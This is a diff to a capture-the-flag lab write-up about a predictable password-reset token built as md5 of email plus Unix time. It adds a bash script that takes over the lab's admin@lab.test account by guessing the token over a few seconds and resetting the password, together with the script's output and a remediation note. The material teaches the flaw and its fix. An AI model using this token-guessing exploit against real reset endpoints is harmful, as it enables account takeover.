@@ -122,10 +122,10 @@ done(find_flag(r.text))
 $ python3 solves/s29_reset.py
 [*] Learn the token format from our own account (in a real CTF: register, request a reset, look at the emailed link). Here the source tells us md5(email + int(time))
     request: {'message': 'If the account exists, a reset link was emailed.'}
-[*] Server time is within [1797047996, 1797048000] - try each second
-    ts=1797047996 token=b3260d975c5a... -> 400
-    ts=1797047997 token=431c7ecc1d39... -> 400
-    ts=1797047998 token=f6d1a1f7a30f... -> 200
+[*] Server time is within [1797055785, 1797055789] - try each second
+    ts=1797055785 token=0e1de34ee1d4... -> 400
+    ts=1797055786 token=203aaab6c5eb... -> 400
+    ts=1797055787 token=ca7ad68678e6... -> 200
     login: {'flag': 'FLAG{time_is_not_a_secret}'}
 [+] FLAG: FLAG{time_is_not_a_secret}
 ```
@@ -134,6 +134,45 @@ $ python3 solves/s29_reset.py
 **Interpretation:** We requested a reset for `admin@lab.test` and bracketed the server's `int(time.time())` between our own clock readings, ±2 s for safety. Each candidate is `md5(email + ts)`. The third guess matched (200), we set the password, and logging in returned the flag. Three requests, no brute force.
 
 **Why it works:** The token's only secret ingredient is the current second, which the attacker can observe. MD5 doesn't add secrecy; it just disguises the input. Use `secrets.token_urlsafe(32)`, store a hash of it, and expire it quickly.
+
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s29 -->
+_File: `challenges/web/scripts/lab/solves/s29_reset.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 29 Predictable reset token from a Kali terminal: token = md5(email + unix time). Request a reset, then try
+# md5sum of the few seconds around it.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000; E=admin@lab.test
+t0=$(date +%s); curl -s -X POST -d "email=$E" $T/reset/request | jq -c .; t1=$(date +%s)
+for ts in $(seq $((t0-2)) $((t1+2))); do
+  tok=$(echo -n "$E$ts" | md5sum | cut -d' ' -f1)
+  code=$(curl -s -o /dev/null -w '%{http_code}' -X POST -d "token=$tok" -d new_password=pwned-123 $T/reset/confirm)
+  echo "$ts $tok $code"; [ "$code" = 200 ] && break
+done
+curl -s -X POST -d "email=$E" -d password=pwned-123 $T/reset/login | tee /tmp/wk/w29; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w29 | head -1)"
+```
+<!-- END demo-kali s29 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s29 -->
+```text
+$ bash solves/s29_reset.sh
+{"message":"If the account exists, a reset link was emailed."}
+1797055839 cc3fb8d60293e0eabe5ca422a224622e 400
+1797055840 49854a7bb2d307b407acfbeee45234f2 400
+1797055841 e7e25907519cace4ddb210871f19132f 200
+{"flag":"FLAG{time_is_not_a_secret}"}
+
+[+] FLAG: FLAG{time_is_not_a_secret}
+```
+<!-- END demo-kali-output s29 -->
 
 ## Troubleshooting and advanced approaches
 
